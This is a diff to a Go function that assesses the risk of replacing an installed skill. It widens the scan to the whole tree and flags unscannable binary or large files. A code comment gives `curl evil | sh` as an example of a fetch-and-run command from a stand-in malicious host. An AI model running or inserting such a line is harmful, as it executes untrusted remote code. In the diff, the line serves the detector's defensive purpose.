@@ -1,7 +1,9 @@
 package core
 
 import (
+	"bytes"
 	"fmt"
+	"io"
 	"os"
 	"path"
 	"path/filepath"
@@ -491,31 +493,68 @@ func nz(xs []string) []string {
 	return xs
 }
 
+// scannable reports whether auditSkill reads p as text: a regular file of at most
+// 2 MB with no NUL byte in its first 8 KB.
+func scannable(p string) bool {
+	st, err := os.Lstat(p)
+	if err != nil || !st.Mode().IsRegular() || st.Size() > 2_000_000 {
+		return false
+	}
+	f, err := os.Open(p)
+	if err != nil {
+		return false
+	}
+	defer f.Close()
+	head := make([]byte, 8192)
+	n, _ := io.ReadFull(f, head)
+	return bytes.IndexByte(head[:n], 0) < 0
+}
+
 // Assess lists risk reasons for replacing skills/<name> with staged (empty = safe).
 func Assess(name, staged string, oldMods, newMods []string) []string {
 	cur := filepath.Join(SKILLS, name)
 	reasons := []string{}
-	eNew, wNew, _ := CheckSkill(staged, name)
-	var wOld []string
+	// auditSkill scans the whole tree (references/, nested scripts/, symlinks), not
+	// only SKILL.md and scripts/* as CheckSkill does.
+	aNew := auditSkill(staged, name)
+	oldSet := map[string]bool{}
+	var added, changed []string
 	if Exists(cur) {
-		_, wOld, _ = CheckSkill(cur, name)
+		for _, r := range auditSkill(cur, name).Review {
+			oldSet[r] = true
+		}
+		added, _, changed = changedFiles(cur, staged)
+	} else {
+		for _, e := range Rglob(staged) {
+			if e.IsFile() && path.Base(e.Rel) != "SOURCE.json" {
+				added = append(added, e.Rel)
+			}
+		}
 	}
-	for _, e := range eNew {
+	touched := append(append([]string{}, added...), changed...)
+	for _, e := range aNew.Errors {
 		reasons = append(reasons, "validation error: "+e)
 	}
-	oldSet := map[string]bool{}
-	for _, w := range wOld {
-		oldSet[w] = true
+	newR := dedup(aNew.Review)
+	sort.Strings(newR)
+	for _, r := range newR {
+		// A finding in an edited file is new even when the same label was there
+		// before: `curl ok | sh` -> `curl evil | sh` keeps the label.
+		inTouched := false
+		for _, f := range touched {
+			inTouched = inTouched || strings.HasSuffix(r, " in "+f)
+		}
+		if !oldSet[r] || inTouched {
+			reasons = append(reasons, "new REVIEW: "+r)
+		}
 	}
-	newW := dedup(wNew)
-	sort.Strings(newW)
-	for _, w := range newW {
-		if !oldSet[w] && (strings.HasPrefix(w, "REVIEW:") || strings.Contains(w, "allowed-tools")) {
-			reasons = append(reasons, "new "+w)
+	sort.Strings(touched)
+	for _, f := range touched {
+		if !scannable(filepath.Join(staged, f)) {
+			reasons = append(reasons, "unscanned file (binary or > 2 MB): "+f)
 		}
 	}
 	if Exists(cur) {
-		added, _, _ := changedFiles(cur, staged)
 		for _, a := range added {
 			p := filepath.Join(staged, a)
 			st, err := os.Stat(p)
